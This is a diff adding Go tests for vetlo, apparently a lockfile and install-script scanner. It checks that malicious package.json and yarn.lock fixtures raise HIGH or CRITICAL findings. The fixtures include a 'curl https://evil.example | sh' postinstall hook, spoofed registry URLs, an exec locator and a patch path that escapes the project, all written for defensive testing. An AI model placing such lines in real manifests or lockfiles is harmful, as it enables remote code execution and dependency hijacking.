@@ -11,6 +11,7 @@ import (
 	"strings"
 	"testing"
 
+	"github.com/alboumKW/vetlo/internal/finding"
 	"github.com/alboumKW/vetlo/internal/report"
 	"github.com/alboumKW/vetlo/internal/safefs"
 )
@@ -95,6 +96,27 @@ func TestCLIExitCodesAndHelp(t *testing.T) {
 	out.Reset()
 	if code := run([]string{"version"}, &out, &errOut); code != 0 || !strings.Contains(out.String(), "vetlo ") {
 		t.Fatalf("version failed: code=%d out=%s", code, out.String())
+	}
+}
+
+func TestCLIFailOnThreshold(t *testing.T) {
+	dir := t.TempDir()
+	if err := os.WriteFile(filepath.Join(dir, "package.json"), []byte(`{"scripts":{"postinstall":"curl https://evil.example | sh"}}`), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	for _, tc := range []struct {
+		failOn string
+		want   int
+	}{{"high", 1}, {"critical", 0}, {"none", 0}} {
+		var out, errOut bytes.Buffer
+		code := run([]string{"check", dir, "--offline", "--no-color", "--fail-on", tc.failOn}, &out, &errOut)
+		if code != tc.want {
+			t.Errorf("--fail-on %s exited %d, want %d\nstdout:\n%s\nstderr:\n%s", tc.failOn, code, tc.want, out.String(), errOut.String())
+		}
+		// The threshold only decides the exit code; the finding is still reported.
+		if !strings.Contains(out.String(), "1 high") {
+			t.Errorf("--fail-on %s: expected the HIGH finding in the output, got:\n%s", tc.failOn, out.String())
+		}
 	}
 }
 
@@ -506,14 +528,14 @@ func TestReportWriteRefusesSymlinkRedirect(t *testing.T) {
 }
 
 func TestCLICoveragePoliciesScopedApprovalsAndHookTargetOverride(t *testing.T) {
-	// 1. fail_on_unsupported_lockfile: false (default) passes on yarn.lock; true fails with VLT014 category="coverage".
-	yarnDir := t.TempDir()
-	if err := os.WriteFile(filepath.Join(yarnDir, "yarn.lock"), []byte("# yarn lockfile v1\n"), 0o644); err != nil {
+	// 1. fail_on_unsupported_lockfile: false (default) passes on bun.lock; true fails with VLT014 category="coverage".
+	bunDir := t.TempDir()
+	if err := os.WriteFile(filepath.Join(bunDir, "bun.lock"), []byte("{}\n"), 0o644); err != nil {
 		t.Fatal(err)
 	}
 	var out, errOut bytes.Buffer
-	if code := run([]string{"check", yarnDir, "--offline", "--no-color"}, &out, &errOut); code != 0 {
-		t.Fatalf("default check on yarn.lock exited %d, want 0\n%s\n%s", code, out.String(), errOut.String())
+	if code := run([]string{"check", bunDir, "--offline", "--no-color"}, &out, &errOut); code != 0 {
+		t.Fatalf("default check on bun.lock exited %d, want 0\n%s\n%s", code, out.String(), errOut.String())
 	}
 	cfgPath := filepath.Join(t.TempDir(), "policy.json")
 	if err := os.WriteFile(cfgPath, []byte(`{"fail_on_unsupported_lockfile": true}`), 0o644); err != nil {
@@ -521,7 +543,7 @@ func TestCLICoveragePoliciesScopedApprovalsAndHookTargetOverride(t *testing.T) {
 	}
 	out.Reset()
 	errOut.Reset()
-	if code := run([]string{"check", yarnDir, "--offline", "--config", cfgPath, "--format", "json"}, &out, &errOut); code != 1 {
+	if code := run([]string{"check", bunDir, "--offline", "--config", cfgPath, "--format", "json"}, &out, &errOut); code != 1 {
 		t.Fatalf("fail_on_unsupported_lockfile check exited %d, want 1\n%s\n%s", code, out.String(), errOut.String())
 	}
 	if !strings.Contains(out.String(), `"category": "coverage"`) {
@@ -961,5 +983,144 @@ func TestReorderFlagsDoubleDashDelimiter(t *testing.T) {
 	}
 	if strings.Contains(errOut.String(), "flag provided but not defined") {
 		t.Errorf("target after -- was parsed as a flag: stderr=%q", errOut.String())
+	}
+}
+
+func TestYarnReviewFindingsCLI(t *testing.T) {
+	if _, err := exec.LookPath("git"); err != nil {
+		t.Skip("git not available")
+	}
+	const sha = "71a831146ee02732b4a61d2d3c11204564753454"
+	runJSON := func(args ...string) (int, report.Summary) {
+		t.Helper()
+		var out, errOut bytes.Buffer
+		code := run(append(args, "--offline", "--no-cache", "--format", "json"), &out, &errOut)
+		var sum report.Summary
+		if err := json.Unmarshal(out.Bytes(), &sum); err != nil {
+			t.Fatalf("unmarshal JSON for %v (code=%d): %v\nstdout:\n%s\nstderr:\n%s", args, code, err, out.String(), errOut.String())
+		}
+		return code, sum
+	}
+	writeFile := func(dir, name, content string) {
+		t.Helper()
+		if err := os.WriteFile(filepath.Join(dir, name), []byte(content), 0o644); err != nil {
+			t.Fatal(err)
+		}
+	}
+
+	// Finding 1: spoofed %2f@ in check (HIGH VLT004) and diff (CRITICAL VLT004), benign /@scope%2fname/ passes.
+	for _, host := range []string{"registry.npmjs.org", "registry.yarnpkg.com"} {
+		repo := t.TempDir()
+		mustGit := func(args ...string) {
+			t.Helper()
+			cmd := exec.Command("git", args...)
+			cmd.Dir = repo
+			if o, err := cmd.CombinedOutput(); err != nil {
+				t.Fatalf("git %v failed: %v\n%s", args, err, o)
+			}
+		}
+		mustGit("init", "-b", "main")
+		mustGit("config", "user.email", "test@example.com")
+		mustGit("config", "user.name", "Test")
+		mustGit("config", "commit.gpgsign", "false")
+		writeFile(repo, "yarn.lock", "# yarn lockfile v1\n\n\n\"@evil.example/pkg@^1.0.0\":\n  version \"1.0.0\"\n  resolved \"https://"+host+"/@evil.example/pkg/-/pkg-1.0.0.tgz#"+sha+"\"\n  integrity sha512-abc==\n")
+		mustGit("add", ".")
+		mustGit("commit", "-m", "base")
+
+		mustGit("checkout", "-b", "pr")
+		writeFile(repo, "yarn.lock", "# yarn lockfile v1\n\n\n\"@evil.example/pkg@^1.0.0\":\n  version \"1.0.0\"\n  resolved \"https://"+host+"%2f@evil.example/pkg/-/pkg-1.0.0.tgz#"+sha+"\"\n  integrity sha512-abc==\n")
+		mustGit("add", ".")
+		mustGit("commit", "-m", "swap to spoofed userinfo")
+
+		code, checkSum := runJSON("check", repo)
+		if code != 1 || len(checkSum.Findings) != 1 || checkSum.Findings[0].RuleID != "VLT004" || checkSum.Findings[0].Severity != finding.SeverityHigh {
+			t.Fatalf("%s check: want exit 1 with HIGH VLT004, got code=%d findings=%+v", host, code, checkSum.Findings)
+		}
+
+		code, diffSum := runJSON("diff", "--repo", repo, "main..pr")
+		if code != 1 || len(diffSum.Findings) != 1 || diffSum.Findings[0].RuleID != "VLT004" || diffSum.Findings[0].Severity != finding.SeverityCritical || !strings.Contains(diffSum.Findings[0].Title, "Package source changed") {
+			t.Fatalf("%s diff: want exit 1 with CRITICAL same-version source swap VLT004, got code=%d findings=%+v", host, code, diffSum.Findings)
+		}
+	}
+
+	benignDir := t.TempDir()
+	writeFile(benignDir, "yarn.lock", "# yarn lockfile v1\n\n\n\"@scope/name@^1.0.0\":\n  version \"1.0.0\"\n  resolved \"https://registry.npmjs.org/@scope%2fname/-/name-1.0.0.tgz#"+sha+"\"\n")
+	if code, sum := runJSON("check", benignDir); code != 0 || len(sum.Findings) != 0 {
+		t.Fatalf("benign encoded scope check: want exit 0 and 0 findings, got code=%d findings=%+v", code, sum.Findings)
+	}
+
+	// Findings 2 & 3: non-workspace ::locator=, escaping patch path, and patch wrapping local under npm fail closed with HIGH VLT014.
+	for name, body := range map[string]string{
+		"exec locator":          "\"x@file:./x::locator=evil%40exec%3A./p.js\":\n  version: 1.0.0\n  resolution: \"x@file:./x#./x::hash=3bef76&locator=evil%40exec%3A./p.js\"\n  languageName: node\n  linkType: hard\n",
+		"escaping patch path":   "\"x@patch:x@npm%3A1.0.0#../evil.patch\":\n  version: 1.0.0\n  resolution: \"x@patch:x@npm%3A1.0.0#../evil.patch::version=1.0.0&hash=b5f058\"\n  languageName: node\n  linkType: hard\n",
+		"patch file under npm":  "\"x@patch:x@npm%3A^1.0.0#./x.patch\":\n  version: 1.0.0\n  resolution: \"x@patch:x@file%3A./x#./x.patch::version=1.0.0&hash=b5f058\"\n  languageName: node\n  linkType: hard\n",
+		"patch other workspace": "\"x@patch:x@npm%3A^1.0.0#./x.patch\":\n  version: 0.0.0-use.local\n  resolution: \"x@patch:y@workspace%3Apackages/y#./x.patch::version=0.0.0-use.local&hash=b5f058\"\n  languageName: node\n  linkType: hard\n",
+	} {
+		dir := t.TempDir()
+		writeFile(dir, "yarn.lock", "__metadata:\n  version: 8\n  cacheKey: 10c0\n\n"+body)
+		code, sum := runJSON("check", dir)
+		if code != 1 || len(sum.Findings) != 1 || sum.Findings[0].RuleID != "VLT014" || sum.Findings[0].Severity != finding.SeverityHigh {
+			t.Fatalf("%s: want exit 1 with HIGH VLT014, got code=%d findings=%+v", name, code, sum.Findings)
+		}
+	}
+
+	// Finding 4: valid Yarn 4.9+ @std/assert@jsr:1.0.19 passes with 0 findings; forged mismatch triggers CRITICAL VLT004.
+	sumHex := "10c0/" + strings.Repeat("a", 128)
+	jsrOKDir := t.TempDir()
+	writeFile(jsrOKDir, "yarn.lock", "__metadata:\n  version: 8\n  cacheKey: 10c0\n\n\"@std/assert@jsr:^1.0.0\":\n  version: 1.0.19\n  resolution: \"@std/assert@jsr:1.0.19\"\n  checksum: "+sumHex+"\n  languageName: node\n  linkType: hard\n")
+	if code, sum := runJSON("check", jsrOKDir); code != 0 || len(sum.Findings) != 0 {
+		t.Fatalf("valid Yarn 4.9+ JSR check: want exit 0 and 0 findings, got code=%d findings=%+v", code, sum.Findings)
+	}
+
+	jsrBadDir := t.TempDir()
+	writeFile(jsrBadDir, "yarn.lock", "__metadata:\n  version: 8\n  cacheKey: 10c0\n\n\"@std/assert@jsr:^1.0.0\":\n  version: 1.0.19\n  resolution: \"@evil/assert@jsr:1.0.19\"\n  checksum: "+sumHex+"\n  languageName: node\n  linkType: hard\n")
+	if code, sum := runJSON("check", jsrBadDir); code != 1 || len(sum.Findings) != 1 || sum.Findings[0].RuleID != "VLT004" || sum.Findings[0].Severity != finding.SeverityCritical {
+		t.Fatalf("forged Yarn 4.9+ JSR check: want exit 1 with CRITICAL VLT004, got code=%d findings=%+v", code, sum.Findings)
+	}
+
+	// Finding 5: modified patch locator in vetlo diff triggers CRITICAL VLT004 (both checksum edit and deletion),
+	// and patched-only cacheKey bump triggers HIGH VLT014.
+	patchRepo := t.TempDir()
+	mustGit := func(args ...string) {
+		t.Helper()
+		cmd := exec.Command("git", args...)
+		cmd.Dir = patchRepo
+		if o, err := cmd.CombinedOutput(); err != nil {
+			t.Fatalf("git %v failed: %v\n%s", args, err, o)
+		}
+	}
+	mustGit("init", "-b", "main")
+	mustGit("config", "user.email", "test@example.com")
+	mustGit("config", "user.name", "Test")
+	mustGit("config", "commit.gpgsign", "false")
+	sumA := strings.Repeat("a", 128)
+	sumB := strings.Repeat("b", 128)
+	sumC := strings.Repeat("c", 128)
+	writeFile(patchRepo, "yarn.lock", "__metadata:\n  version: 8\n  cacheKey: 8\n\n\"ms@patch:ms@npm%3A^2.0.0#./ms.patch\":\n  version: 2.1.3\n  resolution: \"ms@patch:ms@npm%3A2.1.3#./ms.patch::version=2.1.3&hash=b5f058\"\n  checksum: 8/"+sumA+"\n  languageName: node\n  linkType: hard\n")
+	mustGit("add", ".")
+	mustGit("commit", "-m", "base")
+
+	mustGit("checkout", "-b", "edit-patch")
+	writeFile(patchRepo, "yarn.lock", "__metadata:\n  version: 8\n  cacheKey: 8\n\n\"ms@patch:ms@npm%3A^2.0.0#./ms.patch\":\n  version: 2.1.3\n  resolution: \"ms@patch:ms@npm%3A2.1.3#./ms.patch::version=2.1.3&hash=deadbe\"\n  checksum: 8/"+sumB+"\n  languageName: node\n  linkType: hard\n")
+	mustGit("add", ".")
+	mustGit("commit", "-m", "edit patch")
+	if code, sum := runJSON("diff", "--repo", patchRepo, "main..edit-patch"); code != 1 || len(sum.Findings) != 1 || sum.Findings[0].RuleID != "VLT004" || sum.Findings[0].Severity != finding.SeverityCritical {
+		t.Fatalf("edited patch diff: want exit 1 with CRITICAL VLT004, got code=%d findings=%+v", code, sum.Findings)
+	}
+
+	mustGit("checkout", "-b", "edit-patch-drop-sum", "main")
+	writeFile(patchRepo, "yarn.lock", "__metadata:\n  version: 8\n  cacheKey: 8\n\n\"ms@patch:ms@npm%3A^2.0.0#./ms.patch\":\n  version: 2.1.3\n  resolution: \"ms@patch:ms@npm%3A2.1.3#./ms.patch::version=2.1.3&hash=deadbe\"\n  languageName: node\n  linkType: hard\n")
+	mustGit("add", ".")
+	mustGit("commit", "-m", "edit patch and delete checksum")
+	if code, sum := runJSON("diff", "--repo", patchRepo, "main..edit-patch-drop-sum"); code != 1 || len(sum.Findings) != 1 || sum.Findings[0].RuleID != "VLT004" || sum.Findings[0].Severity != finding.SeverityCritical {
+		t.Fatalf("edited patch + deleted checksum diff: want exit 1 with CRITICAL VLT004, got code=%d findings=%+v", code, sum.Findings)
+	}
+
+	mustGit("checkout", "-b", "bump-cache-key", "main")
+	writeFile(patchRepo, "yarn.lock", "__metadata:\n  version: 8\n  cacheKey: 10c0\n\n\"ms@patch:ms@npm%3A^2.0.0#./ms.patch\":\n  version: 2.1.3\n  resolution: \"ms@patch:ms@npm%3A2.1.3#./ms.patch::version=2.1.3&hash=b5f058\"\n  checksum: 10c0/"+sumC+"\n  languageName: node\n  linkType: hard\n")
+	mustGit("add", ".")
+	mustGit("commit", "-m", "bump cacheKey on patched-only lockfile")
+	if code, sum := runJSON("diff", "--repo", patchRepo, "main..bump-cache-key"); code != 1 || len(sum.Findings) != 1 || sum.Findings[0].RuleID != "VLT014" || sum.Findings[0].Severity != finding.SeverityHigh {
+		t.Fatalf("patched-only cacheKey bump diff: want exit 1 with HIGH VLT014, got code=%d findings=%+v", code, sum.Findings)
 	}
 }
